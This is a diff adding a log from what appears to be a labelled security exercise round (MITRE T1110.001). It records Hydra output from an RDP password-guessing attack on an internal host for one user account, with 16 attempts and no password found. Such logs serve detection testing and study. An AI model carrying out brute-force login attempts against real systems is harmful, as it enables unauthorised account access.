@@ -1,0 +1,28 @@
+=== INICIO RODADA 3 (RDP - T1110.001) ===
+2026-12-03T09:48:29-03:00
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-03 09:48:36
+[WARNING] the rdp module is experimental. Please test, report - and if possible, fix.
+[DATA] max 1 task per 1 server, overall 1 task, 16 login tries (l:1/p:16), ~16 tries per task
+[DATA] attacking rdp://10.10.10.100:3389/
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "cssjknvsdjv" - 1 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "sjvnsdknvids" - 2 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "sivsdiovmsd" - 3 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "sdknvdskomvsd" - 4 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "sdimvsdoaoqw=-x" - 5 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "x3q9ud89032d23di" - 6 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "aomca[pc][qwc[]q" - 7 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "apls,cmaosp,cpowa" - 8 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "ca[ps,cpos,c[a" - 9 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "asc,ko-weic902" - 10 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "cwe0-ck939340" - 11 of 16 [child 0] (0/0)
+[STATUS] 11.00 tries/min, 11 tries in 00:01h, 5 to do in 00:01h, 1 active
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "ck4930340934" - 12 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "ck93-4ck9034" - 13 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "k943c-3" - 14 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "d29du023d" - 15 of 16 [child 0] (0/0)
+[ATTEMPT] target 10.10.10.100 - login "ana.silva" - pass "" - 16 of 16 [child 0] (0/0)
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-03 09:50:07
+=== FIM RODADA 3 (RDP - T1110.001) ===
